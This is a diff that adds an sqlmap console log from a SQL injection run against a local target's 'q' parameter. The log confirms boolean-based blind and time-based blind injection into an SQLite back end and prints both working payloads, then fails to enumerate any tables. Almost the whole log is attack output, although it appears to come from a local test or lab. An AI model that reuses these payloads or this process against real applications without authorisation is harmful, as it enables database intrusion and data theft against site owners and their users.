@@ -1,0 +1,112 @@
+        ___
+       __H__
+ ___ ___["]_____ ___ ___  {1.10.12#pip}
+|_ -| . [,]     | .'| . |
+|___|_  [)]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+[*] starting @ 00:42:56 /2026-12-19/
+
+
+[00:42:56] [WARNING] using '<output>' as the output directory
+
+[00:42:56] [INFO] testing connection to the target URL
+
+[00:42:57] [INFO] checking if the target is protected by some kind of WAF/IPS
+
+[00:42:57] [INFO] testing if the target URL content is stable
+
+[00:42:57] [INFO] target URL content is stable
+
+[00:42:57] [INFO] heuristic (basic) test shows that GET parameter 'q' might be SQL injectable (possible DBMS: 'SQLite')
+
+[00:42:57] [INFO] testing for SQL injection on GET parameter 'q'
+for the remaining tests, do you want to include all tests for 'SQLite' extending provided level (2) and risk (1) values? [Y/n] Y
+
+[00:42:57] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+
+[00:42:57] [WARNING] reflective value(s) found and filtering out
+
+[00:42:57] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause (subquery - comment)'
+
+[00:42:58] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause (comment)'
+
+[00:42:58] [INFO] testing 'Boolean-based blind - Parameter replace (original value)'
+
+[00:42:58] [INFO] testing 'Boolean-based blind - Parameter replace (DUAL)'
+
+[00:42:58] [INFO] testing 'Boolean-based blind - Parameter replace (CASE)'
+
+[00:42:58] [INFO] testing 'Generic inline queries'
+
+[00:42:58] [INFO] testing 'SQLite AND boolean-based blind - WHERE or HAVING clause (JSON)'
+
+[00:42:58] [INFO] GET parameter 'q' appears to be 'SQLite AND boolean-based blind - WHERE or HAVING clause (JSON)' injectable (with --code=200)
+
+[00:42:58] [INFO] testing 'SQLite >= 3.9 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON path)'
+
+[00:42:58] [INFO] testing 'SQLite >= 3.9 OR error-based - WHERE or HAVING clause (JSON path)'
+
+[00:42:58] [INFO] testing 'SQLite inline queries'
+
+[00:42:58] [INFO] testing 'SQLite > 2.0 stacked queries (heavy query - comment)'
+
+[00:42:58] [INFO] testing 'SQLite > 2.0 stacked queries (heavy query)'
+
+[00:42:58] [INFO] testing 'SQLite > 2.0 AND time-based blind (heavy query)'
+
+[00:42:58] [INFO] testing 'SQLite > 2.0 OR time-based blind (heavy query)'
+
+[00:43:52] [INFO] GET parameter 'q' appears to be 'SQLite > 2.0 OR time-based blind (heavy query)' injectable 
+
+[00:43:52] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+
+[00:43:52] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found
+
+[00:43:52] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test
+
+[00:43:52] [INFO] target URL appears to have 7 columns in query
+do you want to (re)try to find proper UNION column types with a fuzzy test? [Y/n] Y
+injection not exploitable with NULL values. Do you want to try with a random integer value for option '--union-char'? [Y/n] Y
+
+[00:43:53] [INFO] testing 'Generic UNION query (NULL) - 21 to 40 columns'
+
+[00:43:53] [INFO] checking if the injection point on GET parameter 'q' is a false positive
+
+[00:43:54] [WARNING] parameter length constraining mechanism detected (e.g. Suhosin patch). Potential problems in enumeration phase can be expected
+GET parameter 'q' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+sqlmap identified the following injection point(s) with a total of 279 HTTP(s) requests:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: SQLite AND boolean-based blind - WHERE or HAVING clause (JSON)
+    Payload: q=test')) AND CASE WHEN 7436=7436 THEN 7436 ELSE JSON(CHAR(67,80,78,99)) END AND (('MXRZ'='MXRZ
+    Type: time-based blind
+    Title: SQLite > 2.0 OR time-based blind (heavy query)
+    Payload: q=test')) OR 9352=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2)))) AND (('QkrO'='QkrO
+---
+
+[00:43:54] [INFO] the back-end DBMS is SQLite
+back-end DBMS: SQLite
+
+[00:43:54] [INFO] fetching tables for database: 'SQLite_masterdb'
+
+[00:43:54] [INFO] fetching number of tables for database 'SQLite_masterdb'
+
+[00:43:54] [WARNING] running in a single-thread mode. Please consider usage of option '--threads' for faster data retrieval
+[00:43:54] [INFO] retrieved: 
+[00:43:54] [WARNING] it is very important to not stress the network connection during usage of time-based payloads to prevent potential disruptions 
+
+[00:43:54] [WARNING] in case of continuous data retrieval problems you are advised to try a switch '--no-cast' or switch '--hex'
+
+[00:43:54] [WARNING] unable to retrieve the number of tables for database 'SQLite_masterdb'
+
+[00:43:54] [ERROR] unable to retrieve the table names for any database
+do you want to use common table existence check? [y/N/q] N
+No tables found
+
+[00:43:54] [WARNING] HTTP error codes detected during run:
+500 (Internal Server Error) - 220 times
+
+[00:43:54] [INFO] fetched data logged to text files under '<output>/127.0.0.1'
+[*] ending @ 00:43:54 /2026-12-19/
